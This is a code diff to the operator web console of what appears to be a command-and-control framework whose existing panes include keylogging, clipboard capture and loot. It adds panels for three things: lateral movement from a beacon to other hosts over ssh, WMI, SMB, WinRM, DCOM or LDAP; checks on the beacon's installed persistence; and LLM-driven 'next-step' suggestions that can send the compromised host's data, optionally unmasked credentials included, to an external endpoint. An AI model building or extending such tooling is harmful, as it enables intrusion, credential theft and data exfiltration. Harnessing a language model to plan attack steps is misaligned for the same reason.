@@ -2884,6 +2884,109 @@
     return s;
   }
 
+  function remoteSection(a) {
+    var s = toolSection("remote execution");
+    var out = toolPre();
+    out.style.maxHeight = "300px"; out.style.overflow = "auto";
+    var st = toolStatus("one command on another host, driven by this beacon; ldap takes a query, not a command. A long run may outlast the wait \u2014 the answer lands in the Tasks pane");
+    var proto = document.createElement("select");
+    ["ssh", "wmi", "smb", "winrm", "dcom", "ldap"].forEach(function (p) {
+      var o = el("option", p);
+      o.value = p;
+      proto.appendChild(o);
+    });
+    var targetIn = toolInput("target host");
+    var cmdIn = toolInput("command (ldap: query)");
+    var userIn = toolInput("user (optional)");
+    var row = toolRow();
+    row.appendChild(elb("button", "run remotely", "", function () {
+      var kind = proto.value === "ldap" ? "ldap.query" : proto.value + ".exec";
+      var target = targetIn.value.trim();
+      var command = cmdIn.value.trim();
+      out.style.display = "block";
+      if (!target) { out.textContent = "name a target first"; return; }
+      if (!command) { out.textContent = proto.value === "ldap" ? "name a query first" : "name a command first"; return; }
+      var args = { target: target, command: command };
+      var user = userIn.value.trim();
+      if (user) { args.user = user; }
+      if (!confirmAct("Run " + kind + " on " + target + " via " + proto.value + "? This beacon drives it with its own credentials; the server checks your role and writes an audit line.")) { return; }
+      st.textContent = "running\u2026";
+      out.textContent = "running on " + target + "\u2026";
+      runTask(a, kind, args).then(function (r) {
+        out.textContent = r.text || r.err || "(empty)";
+        st.textContent = (r.text ? "done" : "failed (" + r.state + ")") + " \u00b7 task " + r.tid;
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = "error"; });
+    }));
+    row.appendChild(proto);
+    row.appendChild(targetIn);
+    row.appendChild(cmdIn);
+    row.appendChild(userIn);
+    s.appendChild(row);
+    s.appendChild(st);
+    s.appendChild(out);
+    return s;
+  }
+
+  function persistSection(a) {
+    var s = toolSection("persistence");
+    var out = toolPre();
+    out.style.maxHeight = "280px"; out.style.overflow = "auto";
+    var st = toolStatus("what this beacon installed to survive, and whether it still checks out");
+    function ask(kind, label) {
+      out.style.display = "block";
+      out.textContent = "asking " + label + "\u2026";
+      runTask(a, kind, {}).then(function (r) {
+        out.textContent = label + " \u00b7 task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = label + " failed"; });
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "persistence list", "", function () { ask("persist.list", "persistence list"); }));
+    row.appendChild(elb("button", "persistence verify", "", function () { ask("persist.verify", "persistence verify"); }));
+    row.appendChild(elb("button", "persistence health", "", function () { ask("persist.health", "persistence health"); }));
+    s.appendChild(row);
+    s.appendChild(st);
+    s.appendChild(out);
+    return s;
+  }
+
+  function aiSection(a) {
+    var s = toolSection("next-step suggestions");
+    var out = toolPre();
+    out.style.maxHeight = "340px"; out.style.overflow = "auto";
+    var st = toolStatus("the beacon's own next-step suggestions, drawn from what it can see on this host");
+    var endpointIn = toolInput("LLM endpoint URL (blank = local rules only)");
+    var maskBox = document.createElement("input");
+    maskBox.setAttribute("type", "checkbox");
+    maskBox.checked = true;
+    function ask(kind, args, label) {
+      out.style.display = "block";
+      out.textContent = "asking " + label + "\u2026";
+      runTask(a, kind, args || {}).then(function (r) {
+        out.textContent = label + " \u00b7 task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = label + " failed"; });
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "suggest locally", "", function () { ask("ai.suggest", {}, "local suggestions"); }));
+    row.appendChild(elb("button", "analyze host", "", function () {
+      var args = { mask_creds: maskBox.checked ? "true" : "false" };
+      var ep = endpointIn.value.trim();
+      if (ep) { args.endpoint = ep; }
+      ask("ai.analyze", args, "analyze");
+    }));
+    row.appendChild(endpointIn);
+    row.appendChild(maskBox);
+    row.appendChild(el("span", "mask credentials in the picture", "dim"));
+    s.appendChild(row);
+    var row2 = toolRow();
+    row2.appendChild(el("span", "with an endpoint set, the host picture (credentials masked iff checked) is posted to it from the beacon; blank stays local", "dim"));
+    s.appendChild(row2);
+    s.appendChild(st);
+    s.appendChild(out);
+    return s;
+  }
+
   function addToolsToBeacon(a, pane) {
     pane.appendChild(procsSection(a));
     pane.appendChild(filesSection(a));
@@ -2894,6 +2997,9 @@
     pane.appendChild(keylogSection(a));
     pane.appendChild(clipboardSection(a));
     pane.appendChild(sessionSection(a));
+    pane.appendChild(remoteSection(a));
+    pane.appendChild(persistSection(a));
+    pane.appendChild(aiSection(a));
   }
 
   // ---- the loot pane ------------------------------------------------------
